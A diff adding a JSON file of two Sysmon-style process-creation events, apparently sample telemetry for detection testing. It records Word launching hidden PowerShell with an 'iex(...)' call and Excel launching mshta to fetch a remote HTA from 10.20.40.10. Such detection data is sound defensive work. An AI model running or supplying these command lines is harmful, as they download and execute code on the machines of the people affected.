@@ -1,0 +1,16 @@
+[
+  {
+    "EventID": 1,
+    "Computer": "LR-WS01.lotus.internal",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell -nop -w hidden -c iex(...)",
+    "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE"
+  },
+  {
+    "EventID": 1,
+    "Computer": "LR-WS01.lotus.internal",
+    "Image": "C:\\Windows\\System32\\mshta.exe",
+    "CommandLine": "mshta http://10.20.40.10/a.hta",
+    "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE"
+  }
+]
